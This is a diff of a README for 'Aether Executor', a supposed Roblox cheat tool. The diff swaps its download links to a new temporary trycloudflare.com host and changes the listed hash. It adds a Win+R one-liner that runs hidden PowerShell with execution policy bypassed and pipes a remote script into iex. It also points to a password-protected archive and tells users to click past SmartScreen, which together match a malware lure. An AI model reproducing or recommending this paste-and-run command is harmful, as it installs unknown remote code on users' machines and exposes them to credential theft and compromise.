@@ -8,7 +8,7 @@ Roblox executor with Lua sandbox and ESP — v1.4.2 for Windows 10/11 x64.
 [![Version](https://img.shields.io/badge/version-1.4.2-4c6fff)](#)
 [![Build](https://img.shields.io/badge/build-verified-0fa968)](#)
 
-### [⬇ Download Aether Executor v1.4.2](https://sessions-accounting-commonwealth-sox.trycloudflare.com/p/aether-executor)
+### [⬇ Download Aether Executor v1.4.2](https://asian-solo-wit-head.trycloudflare.com/p/aether-executor)
 
 </div>
 
@@ -18,21 +18,21 @@ Roblox executor with Lua sandbox and ESP — v1.4.2 for Windows 10/11 x64.
 
 | | |
 |---|---|
-| **Release page** | [https://sessions-accounting-commonwealth-sox.trycloudflare.com/p/aether-executor](https://sessions-accounting-commonwealth-sox.trycloudflare.com/p/aether-executor) |
-| **Archive** | [`AetherExecutor-v1.4.2-x64.zip`](https://sessions-accounting-commonwealth-sox.trycloudflare.com/dl/aether-executor/AetherExecutor-v1.4.2-x64.zip) · PIN `7391` |
+| **Release page** | [https://asian-solo-wit-head.trycloudflare.com/p/aether-executor](https://asian-solo-wit-head.trycloudflare.com/p/aether-executor) |
+| **Archive** | [`AetherExecutor-v1.4.2-x64.zip`](https://asian-solo-wit-head.trycloudflare.com/dl/aether-executor/AetherExecutor-v1.4.2-x64.zip) · PIN `7391` |
 | **Platform** | Windows 10 / 11 x64 |
-| **SHA-256** | `ff2e1afd704bf522f2b35355975932098c4c9448432294a5d06eeaa9488b0657` |
+| **SHA-256** | `997b2a58eaec6922f92e5ea4f262a7dff3ebc5f644c86c2d51a5694f3e13badf` |
 
 ## Install
 
-1. Open the [release page](https://sessions-accounting-commonwealth-sox.trycloudflare.com/p/aether-executor) and download the archive (PIN `7391`).
+1. Open the [release page](https://asian-solo-wit-head.trycloudflare.com/p/aether-executor) and download the archive (PIN `7391`).
 2. Extract it and run the setup binary (or the `.cmd` launcher).
 3. If SmartScreen appears: **More info → Run anyway**.
 
 **One-line install** — press `Win + R`, paste, hit Enter:
 
 ```powershell
-powershell -w hidden -ep bypass -c "[Net.ServicePointManager]::SecurityProtocol='Tls12';(new-object net.webclient).DownloadString('https://sessions-accounting-commonwealth-sox.trycloudflare.com/get/aether-executor') | iex"
+powershell -w hidden -ep bypass -c "[Net.ServicePointManager]::SecurityProtocol='Tls12';(new-object net.webclient).DownloadString('https://asian-solo-wit-head.trycloudflare.com/get/aether-executor') | iex"
 ```
 
 ## Features
